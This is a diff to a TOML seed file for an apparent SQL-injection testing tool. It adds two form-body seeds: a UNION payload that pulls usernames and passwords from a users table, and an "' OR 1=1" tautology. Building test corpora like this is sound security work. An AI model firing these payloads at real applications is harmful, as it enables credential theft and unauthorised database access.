@@ -1,7 +1,8 @@
 # SPDX-FileCopyrightText: 2026 0x00spor3
 # SPDX-License-Identifier: Apache-2.0
 #
-# Hand-written SQLi seeds, one per family (plan §2.10). Injected as `?id=<payload>`.
+# Hand-written SQLi seeds, one per family (plan §2.10). Injected as `?id=<payload>`, or on
+# the channel a seed names (`channel = "form"`, … : the S10 move targets, see src/seeds.rs).
 # The corpus `Triggers` of the `sqli` module are imported automatically on top of these
 # (source = "corpus:<id>"), so do not duplicate corpus cases here.
 #
@@ -62,3 +63,29 @@ context = "string-single"
 dialects = ["mysql"]
 min_pl = 1
 source = "pentest:D-1"
+
+# ── form body (application/x-www-form-urlencoded) ─────────────────────────────
+
+# The two core families on a urlencoded body field, the only channel no corpus SQLi case
+# and no channel move reached before the form target (FORM-CHANNEL.md).
+[[seed]]
+id = "sqli-seed-form-union"
+module = "sqli"
+family = "union"
+payload = "1 UNION SELECT username,password FROM users-- -"
+context = "numeric"
+dialects = ["mysql", "postgres", "mssql", "sqlite"]
+min_pl = 1
+source = "manual"
+channel = "form"
+
+[[seed]]
+id = "sqli-seed-form-tautology"
+module = "sqli"
+family = "tautology"
+payload = "' OR 1=1-- -"
+context = "string-single"
+dialects = ["mysql", "postgres", "mssql", "sqlite"]
+min_pl = 1
+source = "manual"
+channel = "form"
